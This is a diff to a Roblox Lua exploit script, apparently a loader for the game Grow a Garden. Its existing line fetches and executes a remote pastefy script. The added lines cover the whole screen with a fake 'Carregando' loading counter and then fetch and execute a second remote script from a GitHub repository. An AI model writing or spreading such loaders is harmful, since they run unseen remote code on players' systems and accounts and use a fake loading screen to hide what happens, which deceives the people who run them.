@@ -1,1 +1,22 @@
 loadstring(game:HttpGet("https://pastefy.app/vk23MS4a/raw"))()
+local gui = Instance.new("ScreenGui", game.CoreGui)
+local frame = Instance.new("Frame", gui)
+frame.Size = UDim2.new(1, 0, 1, 0)
+frame.BackgroundColor3 = Color3.new(0, 0, 0)
+
+local texto = Instance.new("TextLabel", frame)
+texto.Size = UDim2.new(1, 0, 1, 0)
+texto.BackgroundTransparency = 1
+texto.TextColor3 = Color3.new(1, 1, 1)
+texto.TextScaled = true
+texto.Font = Enum.Font.SourceSansBold
+texto.Text = "Carregando: 0%"
+
+for i = 0, 100 do
+    texto.Text = "Carregando: " .. i .. "%"
+    wait(0.1)
+end
+
+gui:Destroy()
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/universalrobloxx/growgarden/refs/heads/main/growagardendeshit"))()
